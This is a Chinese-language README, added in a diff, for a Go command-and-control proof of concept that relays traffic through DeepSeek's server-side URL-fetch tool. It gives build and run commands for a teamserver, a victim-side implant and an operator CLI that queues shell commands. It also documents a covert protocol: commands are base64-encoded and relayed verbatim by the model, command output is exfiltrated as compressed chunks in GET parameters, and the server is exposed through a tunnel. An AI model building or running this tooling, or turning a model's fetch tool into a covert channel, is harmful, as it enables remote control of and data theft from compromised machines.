@@ -1,0 +1,110 @@
+# deepseek-fetch-c2（Go 版）
+
+以 DeepSeek chat 的 server tool (`deepseek_read_url`) 作为跳板实现的 C2 PoC，Go 重写版。
+
+```
+客户机 implant ──调用──> DeepSeek 模型/服务端抓取器 ──GET──> teamserver
+   ^                                                             │
+   └────────── 201 响应正文(经模型原样转述 base64) ────────────────┘
+```
+
+## 目录结构（teamserver 与 implant 完全分开）
+
+```
+.
+├── go.mod
+├── Makefile
+├── internal/proto/        # 双方共享的线协议(Task/HostInfo/BEGIN..END 编解码/base64url)
+├── teamserver/            # 只做服务端: 持久化 session/任务/结果, /c2 + /op/* 接口
+├── implant/               # 只做客户机 agent: 上线/轮询/执行/压缩分片回传
+├── tsctl/                 # 操作端 CLI(连 teamserver /op/*)
+├── tools/ds_ask.py        # DeepSeek 联网问答小工具
+└── bin/                   # make build 产物
+```
+
+## 构建
+
+```bash
+make build        # 产出 bin/teamserver bin/implant bin/tsctl
+make vet
+```
+
+## 运行
+
+```bash
+# 1) teamserver 监听(本地 8899；公网部署时放到带公网 IP 的机器上)
+./bin/teamserver --port 8899 --state ./state
+
+# 2) 客户机直接上线(自动生成并持久化 cid，无需预建 session)
+export DEEPSEEK_API_KEY=sk-...
+./bin/implant --server https://<公网地址/隧道>
+
+# 3) 操作端管理(离线也能投递，任务持久化排队)
+./bin/tsctl --list
+./bin/tsctl --session <cid> --exec "id"
+./bin/tsctl --session <cid> --exec "id" --nowait
+./bin/tsctl --session <cid> --tasks
+./bin/tsctl --session <cid> --results [--task <id>]
+```
+
+公网暴露：可直接部署在具备公网 IP 的主机；本地联调可用 `cloudflared tunnel --url http://127.0.0.1:8899 --protocol http2`。
+
+## 参数
+
+**teamserver**
+| 参数 | 默认 | 说明 |
+|---|---|---|
+| `--port` | 8899 | 监听端口 |
+| `--state` | `./state` | 持久化目录(sessions/tasks/uploads/results/beacons) |
+| `--timeout` | 300 | delivered 多久无结果后重投(秒) |
+| `--online-window` | 30 | 无心跳多少秒视为离线(秒) |
+
+**implant**
+| 参数 | 默认 | 说明 |
+|---|---|---|
+| `--server` | 必填 | teamserver 公网地址(不带 /c2) |
+| `--cid` | 自动 | 不填自动生成 8 字符 cid 并持久化；指定则强制使用 |
+| `--key` | env `DEEPSEEK_API_KEY` | DeepSeek API Key |
+| `--model` | deepseek-flash | 模型名 |
+| `--interval` | 2.0 | 空闲轮询间隔(秒)；有分片/任务时不 sleep |
+| `--max-cycles` | 0 | 0=无限 |
+| `--timeout` | 120 | 单条命令执行超时(秒) |
+| `--state` | `.implant_state.json` | 本地状态(cid/seq/分片队列/历史结果) |
+| `--register-every` | 12 | 每 N 个 beacon 重发一次主机信息 |
+| `--parallel` | 3 | 并发上传分片数(1=串行) |
+
+**tsctl**：`--base`(默认 http://127.0.0.1:8899)、`--list`、`--session`、`--exec`、`--nowait`、`--wait 120`、`--tasks`、`--results`、`--task`。
+
+## 协议要点（Go 版实现）
+
+- beacon 全走 GET：`GET /c2?i=<cid>&s=<seq>[&h=<b64url(HostInfo)>][&rid&c&n&d&t[&z=1]]`
+- 抓取器只把 **2xx** 正文送入模型：teamserver 统一回 **HTTP 201**（非 200），正文：
+  - 有任务：`BEGIN:<base64({"id","cmd","s":seq})>:END`
+  - 无任务：`BEGIN:<base64({})>:END`
+- 客户端拿不到网页原文：SSE 中 `web_fetch_tool_result` 的 `data` 恒为空、正文加密在 `signature`；数据需模型原样转述
+- 上行分片 = 结果 `zlib` 压缩(可压时) → base64url → 450 字符一片，带 `rid/c/n/d/t[&z=1]`；`--parallel` 并发上传
+- 仅分片确认到达后才从本地 pending 移除；失败下轮重发。任务重投由 `History[task_id]` 去重，不重复执行
+- 请求显式 `thinking:{"type":"disabled"}`（默认开启 thinking 会多花 1–5s 和 token）
+- URL 长度敏感：实测 URL ≤ ~560 字符可靠，>~1000 字符模型会把 URL 截断；不要单消息多 URL（模型会改写/截断）
+
+## 状态与持久化
+
+- teamserver：`state/sessions.json`、`tasks.json`、`uploads.json`、`results.jsonl`、`beacons.jsonl`（原子写临时文件+rename）；重启全部保留
+- implant：`--state` 指定 JSON 文件（cid/seq/待上传分片/已执行结果历史）；重启沿用 cid 并续接 seq
+
+## 文档
+
+详细文档在 [docs/README.md](docs/README.md)：
+
+- [docs/architecture.md](docs/architecture.md) 架构、信任边界、完整流程、为什么需要 teamserver、持久化
+- [docs/protocol.md](docs/protocol.md) 线协议与状态机
+- [docs/faq.md](docs/faq.md) 关键疑问 FAQ
+- [docs/feasibility.md](docs/feasibility.md) 可行性实测数据
+- [docs/fetch-vs-chat.md](docs/fetch-vs-chat.md) 独立 Fetch API 与 Chat 服务端工具对比（收费/限速/适用场景/404 上传与 200 下发计费方式）
+- [docs/performance.md](docs/performance.md) 延迟分析与优化记录
+
+## 使用边界与注意
+
+- API Key 通过环境变量读取，不写入代码。
+- 所有流量经第三方模型服务，可能被内容审核或记录；仅用于授权测试与协议研究。
+- 更换身份：删除本地 state 文件后启动；清空服务端数据：删除 `state/` 目录。
